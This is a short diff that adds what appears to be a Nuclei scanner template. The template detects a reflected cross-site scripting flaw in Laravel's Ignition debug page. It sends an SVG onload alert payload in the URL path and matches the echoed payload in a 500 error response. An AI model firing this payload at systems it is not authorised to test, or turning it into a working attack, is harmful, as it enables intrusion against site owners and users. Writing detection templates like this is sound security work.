@@ -1,0 +1,31 @@
+id: laravel-ignition-xss
+info:
+  name: Laravel Ignition - Cross-Site Scripting
+  severity: high
+  tags:
+  - laravel
+  - xss
+  - ignition
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/_ignition/scripts/--><svg%20onload=alert(document.domain)>'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - 'Undefined index: --><svg onload=alert(document.domain)> in file'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 500
+fingerprint:
+  technologies:
+  - laravel
